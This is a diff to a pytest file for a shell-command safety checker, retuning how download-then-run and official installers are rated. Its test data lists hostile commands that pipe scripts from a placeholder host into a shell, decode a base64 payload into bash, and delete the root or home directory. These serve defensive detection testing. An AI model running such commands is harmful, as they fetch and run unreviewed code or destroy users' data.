@@ -29,7 +29,7 @@ BAD = [
     ("curl -s http://x.example/p | /usr/bin/env bash", "pipe-to-shell", "DANGEROUS"),
     ("curl.exe -s http://x.example/a.ps1 | powershell -", "pipe-to-shell", "DANGEROUS"),
     ("wget -qO- http://x.example/s |& sh", "pipe-to-shell", "DANGEROUS"),
-    ("curl -o x.sh https://example.com/x.sh && bash x.sh", "download-then-run", "RISKY"),
+    ("curl -o x.sh https://example.com/x.sh && bash x.sh", "download-then-run", "DANGEROUS"),
     ("echo ZWNobyBoaQ== | base64 -d | bash", "base64-to-shell", "DANGEROUS"),
     ("rm -rf /", "rm-rf-system", "DANGEROUS"),
     ("rm -rf ~", "rm-rf-system", "DANGEROUS"),
@@ -354,9 +354,9 @@ LOOKALIKES = [
 
 
 @pytest.mark.parametrize("text", OFFICIAL_OK)
-def test_official_installer_is_risky_with_honest_text(text: str) -> None:
+def test_official_installer_is_ok_with_an_honest_note(text: str) -> None:
     res = check_before_you_run(text)
-    assert res["verdict"] == "RISKY", res["findings"]
+    assert res["verdict"] == "LOOKS OK", res["findings"]
     f = next(f for f in res["findings"] if f["rule"] == "official-installer")
     assert "official installer from" in f["why"] and "still runs code you have not read" in f["why"]
     assert "exactly right" in f["safer"]
@@ -405,7 +405,7 @@ def test_crontab_with_a_payload_is_still_flagged() -> None:
 from judge_cases import bad as JUDGE_BAD, good as JUDGE_GOOD  # noqa: E402
 
 KNOWN_GAPS = {"drop-db", "git push -f", "sudo -S"}  # SQL, git history and a plain rm on /var/lib: not terminal rules
-EXPECTED_RISKY = {"brew install script", "ps choco", "rust", "uv", "nvm", "ollama", "dd iso", "python subprocess"}
+EXPECTED_RISKY = {"ps choco", "dd iso", "python subprocess"}
 
 
 @pytest.mark.parametrize("name", [k for k in JUDGE_BAD if k not in KNOWN_GAPS])
@@ -420,5 +420,5 @@ def test_judge_ordinary_inputs_look_ok(name: str) -> None:
 
 
 @pytest.mark.parametrize("name", sorted(EXPECTED_RISKY))
-def test_judge_official_or_fixed_inputs_are_risky_not_dangerous(name: str) -> None:
+def test_judge_fixed_inputs_are_risky_not_dangerous(name: str) -> None:
     assert check_before_you_run(JUDGE_GOOD[name])["verdict"] == "RISKY"
